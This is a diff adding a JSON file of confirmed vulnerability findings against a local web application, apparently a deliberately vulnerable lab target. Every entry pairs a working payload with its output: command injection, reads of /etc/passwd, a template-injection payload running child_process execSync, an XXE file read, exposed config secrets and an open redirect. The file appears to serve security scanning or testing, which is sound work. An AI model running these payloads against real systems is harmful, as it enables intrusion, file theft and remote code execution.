@@ -1,0 +1,90 @@
+[
+  {
+    "name": "command_execution",
+    "severity": "CRITICAL",
+    "method": "GET",
+    "url": "http://127.0.0.1:3000/api/spawn?command=id",
+    "request": null,
+    "status": 200,
+    "evidence": "uid=1000(node) gid=1000(node) groups=1000(node)",
+    "expected": "uid=",
+    "confirmed": true
+  },
+  {
+    "name": "command_passwd_read",
+    "severity": "CRITICAL",
+    "method": "GET",
+    "url": "http://127.0.0.1:3000/api/spawn?command=cat%20/etc/passwd",
+    "request": null,
+    "status": 200,
+    "evidence": "root:x:0:0:root:/root:/bin/bash",
+    "expected": "root:x:0:0:",
+    "confirmed": true
+  },
+  {
+    "name": "arbitrary_file_read",
+    "severity": "CRITICAL",
+    "method": "GET",
+    "url": "http://127.0.0.1:3000/api/file?path=/etc/passwd&type=text/plain",
+    "request": null,
+    "status": 200,
+    "evidence": "root:x:0:0:root:/root:/bin/bash",
+    "expected": "root:x:0:0:",
+    "confirmed": true
+  },
+  {
+    "name": "ssti_math",
+    "severity": "CRITICAL",
+    "method": "POST",
+    "url": "http://127.0.0.1:3000/api/render",
+    "request": "{{=7*7}}",
+    "status": 201,
+    "evidence": "49",
+    "expected": "49",
+    "confirmed": true
+  },
+  {
+    "name": "ssti_rce",
+    "severity": "CRITICAL",
+    "method": "POST",
+    "url": "http://127.0.0.1:3000/api/render",
+    "request": "{{= global.process.mainModule.require(\"child_process\").execSync(\"id\").toString() }}",
+    "status": 201,
+    "evidence": "uid=1000(node) gid=1000(node) groups=1000(node)",
+    "expected": "uid=",
+    "confirmed": true
+  },
+  {
+    "name": "xxe_file_read",
+    "severity": "CRITICAL",
+    "method": "POST",
+    "url": "http://127.0.0.1:3000/api/metadata",
+    "request": "<?xml version=\"1.0\"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>\n<foo>&xxe;</foo>",
+    "status": 201,
+    "evidence": "tc/passwd\">\n]>\n<foo>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr",
+    "expected": "root:x:0:0:",
+    "confirmed": true
+  },
+  {
+    "name": "secret_exposure",
+    "severity": "HIGH",
+    "method": "GET",
+    "url": "http://127.0.0.1:3000/api/config",
+    "request": null,
+    "status": 200,
+    "evidence": "{\"awsBucket\": \"https://neuralegion-open-bucket.s3.amazonaws.com\", \"sql\": \"postgres://[REDACTED] \", \"googlemaps\": \"[REDACTED_GOOGLE_KEY]\"}",
+    "expected": "postgres://[REDACTED]",
+    "confirmed": true
+  },
+  {
+    "name": "open_redirect",
+    "severity": "HIGH",
+    "method": "GET",
+    "url": "http://127.0.0.1:3000/api/goto?url=https://evil.example",
+    "request": null,
+    "status": 302,
+    "evidence": "Location: https://evil.example",
+    "expected": "evil.example",
+    "confirmed": true
+  }
+]
